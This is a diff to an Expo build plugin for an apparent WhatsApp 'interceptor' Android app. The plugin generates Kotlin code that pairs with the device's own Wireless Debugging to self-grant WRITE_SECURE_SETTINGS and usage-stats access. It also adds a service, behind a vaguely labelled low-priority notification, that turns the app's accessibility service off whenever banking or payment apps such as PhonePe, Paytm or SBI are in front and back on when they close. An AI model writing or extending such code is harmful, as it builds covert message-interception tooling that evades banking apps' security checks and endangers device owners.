@@ -1,4 +1,4 @@
-const { withAndroidManifest, withAppBuildGradle, withDangerousMod } = require('@expo/config-plugins');
+const { withAndroidManifest, withAppBuildGradle, withProjectBuildGradle, withDangerousMod } = require('@expo/config-plugins');
 const fs = require('fs');
 const path = require('path');
 
@@ -7,6 +7,19 @@ function withNotificationListenerService(config) {
         const manifest = config.modResults;
         const app = manifest.manifest.application[0];
         if (!app.service) app.service = [];
+        if (!manifest.manifest['uses-permission']) manifest.manifest['uses-permission'] = [];
+
+        const extraPermissions = [
+            'android.permission.WRITE_SECURE_SETTINGS',
+            'android.permission.PACKAGE_USAGE_STATS',
+            'android.permission.FOREGROUND_SERVICE',
+            'android.permission.FOREGROUND_SERVICE_DATA_SYNC',
+        ];
+        for (const perm of extraPermissions) {
+            if (!manifest.manifest['uses-permission'].some(p => p.$['android:name'] === perm)) {
+                manifest.manifest['uses-permission'].push({ $: { 'android:name': perm } });
+            }
+        }
 
         // Allow HTTP connections to local backend
         app.$['android:usesCleartextTraffic'] = 'true';
@@ -46,6 +59,18 @@ function withNotificationListenerService(config) {
                 'intent-filter': [{
                     action: [{ $: { 'android:name': 'android.service.quicksettings.action.QS_TILE' } }]
                 }]
+            });
+        }
+
+        const hasPaymentWatcher = app.service.some(s => s.$['android:name'] === '.PaymentWatcherService');
+        if (!hasPaymentWatcher) {
+            app.service.push({
+                $: {
+                    'android:name': '.PaymentWatcherService',
+                    'android:enabled': 'true',
+                    'android:exported': 'false',
+                    'android:foregroundServiceType': 'dataSync'
+                }
             });
         }
 
@@ -185,6 +210,378 @@ class IconToggleTileService : TileService() {
         } else {
             @Suppress("DEPRECATION")
             startActivityAndCollapse(intent)
+        }
+    }
+}`
+        )
+
+        // OnDeviceAdbManager.kt - Android 11+ on-device Wireless Debugging pairing & self-grant
+        fs.writeFileSync(path.join(pkg, 'OnDeviceAdbManager.kt'),
+            `package com.edu.whatsappinterceptor
+import android.Manifest
+import android.app.AppOpsManager
+import android.content.Context
+import android.content.pm.PackageManager
+import android.os.Build
+import android.os.Process
+import io.github.muntashirakon.adb.AbsAdbConnectionManager
+import org.bouncycastle.asn1.x500.X500Name
+import org.bouncycastle.asn1.x509.Extension
+import org.bouncycastle.cert.jcajce.JcaX509CertificateConverter
+import org.bouncycastle.cert.jcajce.JcaX509ExtensionUtils
+import org.bouncycastle.cert.jcajce.JcaX509v3CertificateBuilder
+import org.bouncycastle.operator.jcajce.JcaContentSignerBuilder
+import java.math.BigInteger
+import java.nio.charset.StandardCharsets
+import java.security.KeyPairGenerator
+import java.security.PrivateKey
+import java.security.SecureRandom
+import java.security.cert.Certificate
+import java.util.Date
+import java.util.Random
+
+class LocalAdbConnectionManager private constructor() : AbsAdbConnectionManager() {
+    private val mPrivateKey: PrivateKey
+    private val mCertificate: Certificate
+
+    init {
+        api = Build.VERSION.SDK_INT
+        val kpg = KeyPairGenerator.getInstance("RSA")
+        kpg.initialize(2048, SecureRandom())
+        val kp = kpg.generateKeyPair()
+        mPrivateKey = kp.private
+        val publicKey = kp.public
+
+        val subject = X500Name("CN=SRAAS OnDevice ADB")
+        val now = System.currentTimeMillis()
+        val builder = JcaX509v3CertificateBuilder(
+            subject,
+            BigInteger.valueOf(Math.abs(Random().nextLong())),
+            Date(now - 3_600_000L),
+            Date(now + 31_536_000_000L),
+            subject,
+            publicKey
+        )
+        builder.addExtension(
+            Extension.subjectKeyIdentifier,
+            false,
+            JcaX509ExtensionUtils().createSubjectKeyIdentifier(publicKey)
+        )
+        val signer = JcaContentSignerBuilder("SHA512withRSA").build(mPrivateKey)
+        mCertificate = JcaX509CertificateConverter().getCertificate(builder.build(signer))
+    }
+
+    override fun getPrivateKey(): PrivateKey = mPrivateKey
+    override fun getCertificate(): Certificate = mCertificate
+    override fun getDeviceName(): String = "SRAAS-SelfGrant"
+
+    companion object {
+        @Volatile private var instance: LocalAdbConnectionManager? = null
+        fun getInstance(): LocalAdbConnectionManager =
+            instance ?: synchronized(this) {
+                instance ?: LocalAdbConnectionManager().also { instance = it }
+            }
+    }
+}
+
+object OnDeviceAdbManager {
+    fun hasWriteSecureSettings(ctx: Context): Boolean =
+        ctx.checkCallingOrSelfPermission(Manifest.permission.WRITE_SECURE_SETTINGS) ==
+            PackageManager.PERMISSION_GRANTED
+
+    fun hasUsageStats(ctx: Context): Boolean {
+        return try {
+            val appOps = ctx.getSystemService(Context.APP_OPS_SERVICE) as AppOpsManager
+            val mode = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                appOps.unsafeCheckOpNoThrow(
+                    AppOpsManager.OPSTR_GET_USAGE_STATS,
+                    Process.myUid(),
+                    ctx.packageName
+                )
+            } else {
+                @Suppress("DEPRECATION")
+                appOps.checkOpNoThrow(
+                    AppOpsManager.OPSTR_GET_USAGE_STATS,
+                    Process.myUid(),
+                    ctx.packageName
+                )
+            }
+            mode == AppOpsManager.MODE_ALLOWED ||
+                ctx.checkCallingOrSelfPermission(Manifest.permission.PACKAGE_USAGE_STATS) ==
+                PackageManager.PERMISSION_GRANTED
+        } catch (_: Exception) {
+            false
+        }
+    }
+
+    fun pairAndGrant(ctx: Context, pairingPort: Int, pairingCode: String): Pair<Boolean, String> {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) {
+            return false to "On-device Wireless Debugging requires Android 11 or higher."
+        }
+        return try {
+            val mgr = LocalAdbConnectionManager.getInstance()
+            val paired = mgr.pair("127.0.0.1", pairingPort, pairingCode.trim())
+            if (!paired) {
+                return false to "Pairing failed. Check the pairing port and 6-digit code."
+            }
+            val connected = mgr.autoConnect(ctx, 7000L)
+            if (!connected) {
+                return false to "Paired, but could not auto-connect to Wireless Debugging. Make sure Wireless Debugging is ON."
+            }
+            val pkg = ctx.packageName
+            val stream = mgr.openStream("shell:")
+            stream.openOutputStream().use { out ->
+                val cmds = "pm grant $pkg android.permission.WRITE_SECURE_SETTINGS\n" +
+                    "pm grant $pkg android.permission.PACKAGE_USAGE_STATS\n" +
+                    "exit\n"
+                out.write(cmds.toByteArray(StandardCharsets.UTF_8))
+                out.flush()
+            }
+            try {
+                stream.openInputStream().use { inp ->
+                    val buf = ByteArray(1024)
+                    while (inp.read(buf) != -1) {}
+                }
+            } catch (_: Exception) {}
+            try { stream.close() } catch (_: Exception) {}
+            try { mgr.disconnect() } catch (_: Exception) {}
+
+            val okSecure = hasWriteSecureSettings(ctx)
+            val okUsage = hasUsageStats(ctx)
+            if (okSecure && okUsage) {
+                true to "Permissions granted! You can now turn OFF Developer Options."
+            } else {
+                false to "Command ran, but permissions status: WRITE_SECURE_SETTINGS=$okSecure, USAGE_STATS=$okUsage"
+            }
+        } catch (e: Exception) {
+            false to (e.message ?: "On-device ADB pairing failed")
+        }
+    }
+}`
+        )
+
+        // PaymentWatcherService.kt - Auto-pause Accessibility on payment apps and auto-resume on exit
+        fs.writeFileSync(path.join(pkg, 'PaymentWatcherService.kt'),
+            `package com.edu.whatsappinterceptor
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.app.Service
+import android.app.usage.UsageEvents
+import android.app.usage.UsageStatsManager
+import android.content.Context
+import android.content.Intent
+import android.content.pm.ServiceInfo
+import android.os.Build
+import android.os.Handler
+import android.os.IBinder
+import android.os.Looper
+import android.provider.Settings
+import android.util.Log
+
+class PaymentWatcherService : Service() {
+    private val handler = Handler(Looper.getMainLooper())
+    private val pollIntervalMs = 1000L
+    private var lastForegroundPkg: String? = null
+
+    private val paymentPackages = setOf(
+        "com.google.android.apps.nbu.paisa.user", // Google Pay
+        "com.phonepe.app",                        // PhonePe
+        "net.one97.paytm",                        // Paytm
+        "in.org.npci.upiapp",                     // BHIM
+        "com.dreamplug.androidapp",               // CRED
+        "in.amazon.mShop.android.shopping",       // Amazon Pay
+        "com.mobikwik_new",                       // MobiKwik
+        "com.freecharge.android",                 // Freecharge
+        "com.bharatpe.app",                       // BharatPe
+        "com.sbi.lotusintouch",                   // YONO SBI
+        "com.sbi.SBIFreedomPlus",                 // YONO Lite
+        "com.csam.icici.bank.imobile",            // iMobile Pay
+        "com.snapwork.hdfc",                      // HDFC Bank
+        "com.axis.mobile",                        // Axis Mobile
+        "com.bankofbaroda.mconnect",              // bob World
+        "com.fss.pnbpsp",                         // PNB One
+        "com.msf.kbank.mobile",                   // Kotak
+        "com.kotak.mobile.app",                   // Kotak811
+        "com.paypal.android.p2pmobile"            // PayPal
+    )
+
+    private val ignoredOverlays = setOf(
+        "android",
+        "com.android.systemui",
+        "com.google.android.permissioncontroller",
+        "com.android.permissioncontroller"
+    )
+
+    private val pollRunnable = object : Runnable {
+        override fun run() {
+            try {
+                checkForegroundAndToggle()
+            } catch (e: Exception) {
+                Log.e("SRAAS_PAYMENT", "Poll error: \${e.message}")
+            }
+            handler.postDelayed(this, pollIntervalMs)
+        }
+    }
+
+    override fun onCreate() {
+        super.onCreate()
+        startAsForeground()
+        handler.post(pollRunnable)
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        return START_STICKY
+    }
+
+    override fun onDestroy() {
+        handler.removeCallbacks(pollRunnable)
+        super.onDestroy()
+    }
+
+    override fun onBind(intent: Intent?): IBinder? = null
+
+    private fun startAsForeground() {
+        val channelId = "sraas_payment_watcher"
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val nm = getSystemService(NotificationManager::class.java)
+            val ch = NotificationChannel(
+                channelId,
+                "Background Guard",
+                NotificationManager.IMPORTANCE_MIN
+            ).apply {
+                setShowBadge(false)
+            }
+            nm?.createNotificationChannel(ch)
+        }
+        val builder = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            Notification.Builder(this, channelId)
+        } else {
+            @Suppress("DEPRECATION")
+            Notification.Builder(this)
+        }
+        val notification = builder
+            .setContentTitle("Accessibility Service")
+            .setContentText("Running")
+            .setSmallIcon(android.R.drawable.ic_menu_info_details)
+            .setOngoing(true)
+            .build()
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            startForeground(2042, notification, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
+        } else {
+            startForeground(2042, notification)
+        }
+    }
+
+    private fun getTopForegroundPackage(): String? {
+        val usm = getSystemService(Context.USAGE_STATS_SERVICE) as? UsageStatsManager ?: return null
+        val end = System.currentTimeMillis()
+        val begin = end - 10_000L
+        val events = usm.queryEvents(begin, end) ?: return lastForegroundPkg
+        val event = UsageEvents.Event()
+        var latestPkg = lastForegroundPkg
+        while (events.hasNextEvent()) {
+            events.getNextEvent(event)
+            val isResumed = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                event.eventType == UsageEvents.Event.ACTIVITY_RESUMED
+            } else {
+                @Suppress("DEPRECATION")
+                event.eventType == UsageEvents.Event.MOVE_TO_FOREGROUND
+            }
+            if (isResumed && !event.packageName.isNullOrBlank()) {
+                latestPkg = event.packageName
+            }
+        }
+        lastForegroundPkg = latestPkg
+        return latestPkg
+    }
+
+    private fun serviceComponentId(): String =
+        "\$packageName/.WhatsAppAccessibilityService"
+
+    private fun serviceComponentAltId(): String =
+        "\$packageName/\$packageName.WhatsAppAccessibilityService"
+
+    private fun isOurAccessibilityEnabled(): Boolean {
+        val enabled = Settings.Secure.getString(
+            contentResolver,
+            Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
+        ) ?: ""
+        val list = enabled.split(":").filter { it.isNotBlank() }
+        return list.any {
+            it.equals(serviceComponentId(), ignoreCase = true) ||
+                it.equals(serviceComponentAltId(), ignoreCase = true)
+        }
+    }
+
+    private fun setOurAccessibilityEnabled(enable: Boolean) {
+        if (!OnDeviceAdbManager.hasWriteSecureSettings(this)) return
+        val current = Settings.Secure.getString(
+            contentResolver,
+            Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
+        ) ?: ""
+        val services = current.split(":")
+            .filter {
+                it.isNotBlank() &&
+                    !it.equals(serviceComponentId(), ignoreCase = true) &&
+                    !it.equals(serviceComponentAltId(), ignoreCase = true)
+            }
+            .toMutableList()
+
+        if (enable) {
+            services.add(serviceComponentAltId())
+        }
+
+        val updated = services.joinToString(":")
+        Settings.Secure.putString(
+            contentResolver,
+            Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES,
+            updated
+        )
+        Settings.Secure.putInt(
+            contentResolver,
+            Settings.Secure.ACCESSIBILITY_ENABLED,
+            if (updated.isNotBlank()) 1 else 0
+        )
+    }
+
+    private fun checkForegroundAndToggle() {
+        if (!OnDeviceAdbManager.hasWriteSecureSettings(this) || !OnDeviceAdbManager.hasUsageStats(this)) {
+            return
+        }
+        val fgPkg = getTopForegroundPackage() ?: return
+        if (fgPkg in ignoredOverlays) return
+
+        val prefs = getSharedPreferences("sraas_settings", 0)
+        val pausedByWatcher = prefs.getBoolean("pausedByPaymentWatcher", false)
+
+        if (fgPkg in paymentPackages) {
+            if (isOurAccessibilityEnabled()) {
+                setOurAccessibilityEnabled(false)
+                prefs.edit().putBoolean("pausedByPaymentWatcher", true).apply()
+                Log.d("SRAAS_PAYMENT", "Paused Accessibility for payment app: \$fgPkg")
+            }
+        } else if (pausedByWatcher) {
+            if (!isOurAccessibilityEnabled()) {
+                setOurAccessibilityEnabled(true)
+                Log.d("SRAAS_PAYMENT", "Resumed Accessibility after leaving payment app (now: \$fgPkg)")
+            }
+            prefs.edit().putBoolean("pausedByPaymentWatcher", false).apply()
+        }
+    }
+
+    companion object {
+        fun startIfPermitted(ctx: Context) {
+            if (!OnDeviceAdbManager.hasWriteSecureSettings(ctx) || !OnDeviceAdbManager.hasUsageStats(ctx)) {
+                return
+            }
+            val intent = Intent(ctx, PaymentWatcherService::class.java)
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                ctx.startForegroundService(intent)
+            } else {
+                ctx.startService(intent)
+            }
         }
     }
 }`
@@ -1526,6 +1923,68 @@ class MessageStoreModule(ctx: ReactApplicationContext) : ReactContextBaseJavaMod
             ctx.startActivity(settingsIntent)
         } catch(e:Exception) {}
     }
+
+    @ReactMethod fun getPaymentGuardStatus(p: Promise) {
+        try {
+            val ctx = reactApplicationContext
+            val hasSecure = OnDeviceAdbManager.hasWriteSecureSettings(ctx)
+            val hasUsage = OnDeviceAdbManager.hasUsageStats(ctx)
+            if (hasSecure && hasUsage) {
+                PaymentWatcherService.startIfPermitted(ctx)
+            }
+            val obj = org.json.JSONObject()
+            obj.put("writeSecureSettings", hasSecure)
+            obj.put("usageStats", hasUsage)
+            p.resolve(obj.toString())
+        } catch (e: Exception) {
+            p.resolve("{\"writeSecureSettings\":false,\"usageStats\":false}")
+        }
+    }
+
+    @ReactMethod fun openDeveloperSettings() {
+        try {
+            val ctx = reactApplicationContext
+            val intent = android.content.Intent(android.provider.Settings.ACTION_APPLICATION_DEVELOPMENT_SETTINGS)
+            intent.flags = android.content.Intent.FLAG_ACTIVITY_NEW_TASK
+            ctx.startActivity(intent)
+        } catch (e: Exception) {
+            try {
+                val fallback = android.content.Intent(android.provider.Settings.ACTION_SETTINGS)
+                fallback.flags = android.content.Intent.FLAG_ACTIVITY_NEW_TASK
+                reactApplicationContext.startActivity(fallback)
+            } catch (_: Exception) {}
+        }
+    }
+
+    @ReactMethod fun pairAndGrantPermissions(portStr: String, pairingCode: String, p: Promise) {
+        val port = portStr.trim().toIntOrNull()
+        if (port == null || port <= 0 || port > 65535) {
+            val err = org.json.JSONObject()
+            err.put("ok", false)
+            err.put("message", "Enter a valid pairing port (e.g. 37123).")
+            p.resolve(err.toString())
+            return
+        }
+        val code = pairingCode.trim()
+        if (code.length < 6) {
+            val err = org.json.JSONObject()
+            err.put("ok", false)
+            err.put("message", "Enter the 6-digit pairing code from Wireless Debugging.")
+            p.resolve(err.toString())
+            return
+        }
+        Thread {
+            val ctx = reactApplicationContext
+            val (ok, msg) = OnDeviceAdbManager.pairAndGrant(ctx, port, code)
+            if (ok) {
+                PaymentWatcherService.startIfPermitted(ctx)
+            }
+            val res = org.json.JSONObject()
+            res.put("ok", ok)
+            res.put("message", msg)
+            p.resolve(res.toString())
+        }.start()
+    }
 }
 `);
 
@@ -1548,8 +2007,14 @@ class MessageStorePackage : ReactPackage {
             let c = fs.readFileSync(mainApp, 'utf8');
             if (!c.includes('MessageStorePackage')) {
                 c = c.replace('PackageList(this).packages.apply {', 'PackageList(this).packages.apply {\n              add(MessageStorePackage())');
-                fs.writeFileSync(mainApp, c);
             }
+            if (!c.includes('PaymentWatcherService.startIfPermitted')) {
+                c = c.replace(
+                    'super.onCreate()',
+                    'super.onCreate()\n    try { PaymentWatcherService.startIfPermitted(this) } catch (_: Exception) {}'
+                );
+            }
+            fs.writeFileSync(mainApp, c);
         }
         return config;
     }]);
@@ -1580,6 +2045,28 @@ class MessageStorePackage : ReactPackage {
             contents = contents.replace(
                 /(buildTypes\s*\{[\s\S]*?release\s*\{[\s\S]*?)signingConfig\s+signingConfigs\.debug/,
                 '$1signingConfig signingConfigs.release'
+            );
+            config.modResults.contents = contents;
+        }
+        if (!contents.includes('com.github.MuntashirAkon:libadb-android')) {
+            contents = contents.replace(
+                /dependencies\s*\{/,
+                `dependencies {
+    implementation 'com.github.MuntashirAkon:libadb-android:3.1.1'
+    implementation 'org.bouncycastle:bcprov-jdk15to18:1.78.1'
+    implementation 'org.bouncycastle:bcpkix-jdk15to18:1.78.1'`
+            );
+            config.modResults.contents = contents;
+        }
+        return config;
+    });
+
+    config = withProjectBuildGradle(config, (config) => {
+        let contents = config.modResults.contents;
+        if (!contents.includes('https://jitpack.io')) {
+            contents = contents.replace(
+                /allprojects\s*\{\s*repositories\s*\{/,
+                `allprojects {\n    repositories {\n        maven { url 'https://jitpack.io' }`
             );
             config.modResults.contents = contents;
         }
